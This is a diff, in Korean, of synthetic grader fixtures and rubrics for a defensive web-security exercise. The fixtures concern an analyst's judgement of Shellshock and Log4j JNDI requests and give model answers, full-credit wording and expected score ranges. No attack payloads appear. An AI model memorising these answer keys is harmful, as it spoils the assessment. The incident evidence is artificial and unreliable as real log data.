+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다.
       output: ''
-      interpretation: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다.
-        두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 10
@@ -1247,12 +1389,14 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-blue-03
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다.
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
       interpretation: ''
     expected_score_range:
     - 0
@@ -1282,8 +1426,8 @@ blue_missions:
         시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고
         적용 결과를 만들지 않는다.
 
-        학습자의 해석: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
-        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+        학습자의 해석: 서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
       - '세부 배점과 부분 인정:
 
         input 6점: 만점=서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. 부분 3점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
@@ -1292,9 +1436,9 @@ blue_missions:
         output 5점: 만점=해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만
         제시하고 적용 결과를 만들지 않는다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
 
-        interpretation 4점: 만점=서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스
-        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계
-        설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
+        interpretation 4점: 만점=서비스의 Log4j·Bash 사용 위치와 버전을 자산 목록에서 확인하고 해당 구성요소를 패치한다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI
+        요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
+        확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
       - 출력 예시는 실측이 아니다. 실제 사건 증거와 일치하는 다른 값·오류·결과 부재를 인정하며, 미실행 조치의 결과는 요구하지 않는다. 세 항목의 중복 문구만으로 점수를 주지 않는다.
       negative_signs:
       - 표식·계정·대상이 현재 배틀과 불일치
@@ -1371,9 +1515,10 @@ blue_missions:
       시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
       결과를 만들지 않는다.
 
-      학습자의 해석: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
-      존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
-    explanation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      학습자의 해석: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록
+      경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+    explanation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
+      존재한다고 단정하지 않는다.
     equivalents:
     - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
     common_errors:
@@ -1386,8 +1531,8 @@ blue_missions:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       output: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
         결과를 만들지 않는다.
-      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
-        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
   rubric:
   - id: input
     points: 3
@@ -1407,8 +1552,8 @@ blue_missions:
   - id: interpretation
     points: 4
     description: 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
-      존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+    full_credit: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록
+      경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 2
@@ -1418,14 +1563,16 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
-        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 10
     - 10
@@ -1450,14 +1597,16 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: ''
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
-        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 7
@@ -1467,14 +1616,15 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       output: ''
-      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이
-        서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며
+        웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 0
     - 7
@@ -1484,12 +1634,14 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-01
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다.
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
       interpretation: ''
     expected_score_range:
     - 0
@@ -1519,8 +1671,8 @@ blue_missions:
         시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고
         적용 결과를 만들지 않는다.
 
-        학습자의 해석: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
-        존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
+        학습자의 해석: 취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록
+        경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
       - '세부 배점과 부분 인정:
 
         input 3점: 만점=동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 판정 근거를 비교한다. 부분 1점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력,
@@ -1529,9 +1681,9 @@ blue_missions:
         output 3점: 만점=해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만
         제시하고 적용 결과를 만들지 않는다. 부분 1점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
 
-        interpretation 4점: 만점=취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는
-        없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이
-        불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
+        interpretation 4점: 만점=취약점 악용 형태의 입력은 확인되지만 실행 조건과 RCE 성공 여부는 추가 검증이 필요하다. Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI
+        요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음
+        확인을 설명한다. 부분 2점=목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다. 0점=미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.'
       - 출력 예시는 실측이 아니다. 실제 사건 증거와 일치하는 다른 값·오류·결과 부재를 인정하며, 미실행 조치의 결과는 요구하지 않는다. 세 항목의 중복 문구만으로 점수를 주지 않는다.
       negative_signs:
       - 표식·계정·대상이 현재 배틀과 불일치
@@ -1608,9 +1760,11 @@ blue_missions:
       시스템 반응: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
       결과를 만들지 않는다.
 
-      학습자의 해석: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스
-      근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.'
-    explanation: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      학습자의 해석: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. Shellshock 요청은 403·31166으로 탐지·차단됐고
+      JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
+      다음 확인을 설명한다.'
+    explanation: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에
+      존재한다고 단정하지 않는다.
     equivalents:
     - 의미가 같으면 띄어쓰기·명령 옵션 순서·동등한 DQL 괄호·한국어 표현 차이를 허용한다. 단 대상, 시간 범위, 증거와 결론은 일치해야 한다.
     common_errors:
@@ -1623,8 +1777,9 @@ blue_missions:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 확인한 사실과 후속 조치 담당·검증 항목을 정리한다.
       output: 해당 시도에 대응하는 실제 로그·응답·오류 또는 검색 결과와 시각·대상·출처를 제시한다. 결과 부재도 확인한 검색 범위와 수집 상태를 설명하면 인정한다. 미실행 대응안은 기존 관측만 제시하고 적용
         결과를 만들지 않는다.
-      interpretation: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나
-        자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      interpretation: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. Shellshock 요청은 403·31166으로
+        탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에
+        따라 판정 범위와 다음 확인을 설명한다.
   rubric:
   - id: input
     points: 3
@@ -1644,8 +1799,9 @@ blue_missions:
   - id: interpretation
     points: 4
     description: 학습자의 해석의 미션 적합성과 실제 증거 연결을 평가한다.
-    full_credit: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식
-      프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+    full_credit: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. Shellshock 요청은 403·31166으로 탐지·차단됐고
+      JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와
+      다음 확인을 설명한다.
     partial_credit: 목적과 핵심 의미는 맞지만 대상·시각·근거 또는 한계 설명이 불완전하다.
     zero_credit: 미입력, 관련 없는 답, 증거 조작 또는 실제 기록과 모순되는 주장.
     partial_points: 2
@@ -1655,14 +1811,17 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-02
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 확인한 사실과 후속 조치 담당·검증 항목을 정리한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 확인한 사실과 후속 조치 담당·검증 항목을 정리한다.
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나
-        자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
+      interpretation: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. Shellshock 요청은 403·31166으로
+        탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에
+        따라 판정 범위와 다음 확인을 설명한다.
     expected_score_range:
     - 10
     - 10
@@ -1687,14 +1846,17 @@ blue_missions:
       kind: synthetic-grader-fixture
       scenario: xoc-web-07
       mission: xoc-web-07-purple-02
-      instructor_evidence: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.
+      instructor_evidence: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스 근거는 없다.
+        두 취약점이 서비스에 존재한다고 단정하지 않는다.
       action_confirmed: 동일 사건의 요청·응답·로그를 시각·대상·표식으로 연결하고, 확인한 사실과 후속 조치 담당·검증 항목을 정리한다.
       purpose: 정적 채점 회귀용 합성 사건 문맥. 실환경 출력 또는 학습자 답안으로 배포하지 않는다.
     submission:
       input: ''
-      output: '제공된 회귀 사건 자료를 확인했다: 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나 자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
-      interpretation: JNDI와 Bash 함수 형태 요청을 별도 거래로 분류했다. 구성요소 영향도를 확인해 패치하고 콜백·프로세스 증거를 추가 조사한다. 두 요청에 대한 탐지·차단만 존재하고 연결 콜백이나
-        자식 프로세스 근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다. 예시와 실측이 다르면 실측 근거에 따라 판정 범위와 다음 확인을 설명한다.
+      output: '제공된 회귀 사건 자료를 확인했다: Shellshock 요청은 403·31166으로 탐지·차단됐고 JNDI 요청은 200이며 웹 기록 경보가 없다. 두 요청 모두 연결 콜백이나 자식 프로세스
+        근거는 없다. 두 취약점이 서비스에 존재한다고 단정하지 않는다.'
